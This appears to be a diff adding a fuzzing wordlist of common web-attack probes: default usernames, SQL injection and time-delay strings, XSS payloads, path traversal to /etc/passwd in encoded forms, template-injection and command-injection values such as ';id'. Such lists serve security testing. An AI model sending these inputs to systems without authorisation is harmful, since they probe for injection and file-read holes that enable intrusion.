@@ -1,0 +1,27 @@
+admin
+administrator
+root
+test
+guest
+' OR '1'='1
+' OR '1'='2
+"><script>alert(1)</script>
+<img src=x onerror=alert(1)>
+javascript:alert(1)
+../../../../etc/passwd
+....//....//....//etc/passwd
+%2e%2e%2f%2e%2e%2fetc%2fpasswd
+%00
+1;WAITFOR DELAY '0:0:5'--
+1 AND SLEEP(5)
+{{7*7}}
+${7*7}
+<%= 7*7 %>
+$(id)
+;id
+|id
+true
+false
+0
+-1
+9999999999
